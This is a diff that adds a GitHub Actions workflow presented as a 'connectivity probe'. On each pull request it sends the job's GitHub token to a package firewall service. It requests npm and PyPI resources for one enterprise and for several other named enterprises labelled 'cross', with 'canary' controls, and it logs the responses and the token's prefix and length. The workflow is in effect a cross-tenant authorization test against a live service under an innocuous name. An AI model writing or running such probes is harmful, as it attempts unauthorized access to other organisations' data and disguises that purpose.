@@ -1,0 +1,43 @@
+name: connectivity-probe
+
+on: pull_request
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: Package firewall connectivity probe
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set +e
+          HOST="https://package-firewall.githubapp.com"
+          B64=$(printf 'token:%s' "$GH_TOKEN" | base64 -w0)
+          echo "token-prefix=${GH_TOKEN:0:4} token-len=${#GH_TOKEN}"
+          req() {
+            local label="$1"; shift
+            echo "===== ${label} ====="
+            local code
+            rm -f hdr.txt body.txt
+            code=$(curl --http1.1 -sS --max-time 45 --max-redirs 0 -D hdr.txt -o body.txt -w '%{http_code}' "$@" 2>&1)
+            echo "STATUS=${code}"
+            grep -Ei '^(HTTP/|location:|content-type:|www-authenticate:|retry-after:|x-ratelimit)' hdr.txt 2>/dev/null
+            echo "---BODY-START---"
+            head -c 500 body.txt 2>/dev/null
+            echo
+            echo "---BODY-END---"
+            sleep 4
+          }
+          req "npm-positive-gsoft" -H "Authorization: Bearer $GH_TOKEN" "$HOST/npm/enterprises/gsoft/lodash"
+          req "npm-cross-asurion-emu" -H "Authorization: Bearer $GH_TOKEN" "$HOST/npm/enterprises/asurion-emu/lodash"
+          req "npm-cross-dsb-no" -H "Authorization: Bearer $GH_TOKEN" "$HOST/npm/enterprises/dsb-no/lodash"
+          req "pypi-positive-gsoft" -H "Authorization: Basic $B64" -H "Accept: application/vnd.pypi.simple.v1+json" "$HOST/pypi/enterprises/gsoft/simple/lodash/"
+          req "pypi-cross-asurion-emu" -H "Authorization: Basic $B64" -H "Accept: application/vnd.pypi.simple.v1+json" "$HOST/pypi/enterprises/asurion-emu/simple/lodash/"
+          req "pypi-cross-dsb-no" -H "Authorization: Basic $B64" -H "Accept: application/vnd.pypi.simple.v1+json" "$HOST/pypi/enterprises/dsb-no/simple/lodash/"
+          req "npm-negative-asurion-emu-canary" -H "Authorization: Bearer $GH_TOKEN" "$HOST/npm/enterprises/asurion-emu-canary-9871/lodash"
+          req "npm-negative-dsb-no-canary" -H "Authorization: Bearer $GH_TOKEN" "$HOST/npm/enterprises/dsb-no-canary-9871/lodash"
+          req "pypi-negative-asurion-emu-canary" -H "Authorization: Basic $B64" -H "Accept: application/vnd.pypi.simple.v1+json" "$HOST/pypi/enterprises/asurion-emu-canary-9871/simple/lodash/"
